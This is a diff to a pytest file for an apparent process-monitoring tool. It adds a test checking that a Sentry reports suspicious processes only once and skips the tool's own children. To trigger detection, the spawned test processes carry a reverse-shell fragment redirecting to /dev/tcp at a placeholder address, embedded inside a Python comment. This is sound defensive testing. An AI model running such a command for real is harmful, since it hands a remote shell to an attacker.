@@ -8,7 +8,7 @@ import pytest
 from michel.actions import ActionError, Gate, actions_for
 from michel.analysis import score
 from michel.origin import Origin
-from michel.processes import _origin, check_process, scan
+from michel.processes import Sentry, _origin, check_process, scan
 
 
 @pytest.fixture
@@ -143,3 +143,37 @@ def test_script_counts_more_than_its_interpreter(tmp_path):
         event = find(process.pid).event
         process.kill()
     assert event.trust <= 60 and "inconnue" in event.origin
+
+
+def test_sentry_reports_existing_then_new_only_once(tmp_path):
+    def start(text):
+        path = tmp_path / text
+        # « /tmp/ » compte ici, où que soit le dossier de test.
+        code = f"# {text} >& /dev/tcp/203.0.113.5/4444\nprint(flush=True); input()"
+        path.write_text(code)
+        process = subprocess.Popen(
+            [sys.executable, "-c", code], stdin=subprocess.PIPE, stdout=subprocess.PIPE
+        )
+        assert process.stdout
+        process.stdout.readline()
+        return process
+
+    def mine(found):
+        return {p.pid for p in found} & {p.pid for p in running}
+
+    # Lancés par le test, donc enfants de Michel : à compter quand même ici.
+    with pytest.MonkeyPatch.context() as patch:
+        patch.setattr("michel.processes.os.getpid", lambda: 0)
+        running = [start("un")]
+        sentry = Sentry()
+        assert mine(sentry.check()) == {running[0].pid}
+        assert mine(sentry.check(everything=True)) == set()
+        running.append(start("deux"))
+        # Même programme et mêmes signes : déjà signalé.
+        assert mine(sentry.check()) == set()
+        assert mine(Sentry().check()) != set()
+    # Avec le vrai numéro, un enfant de Michel n'alerte pas.
+    assert mine(Sentry().check()) == set()
+    for process in running:
+        process.kill()
+        process.communicate()
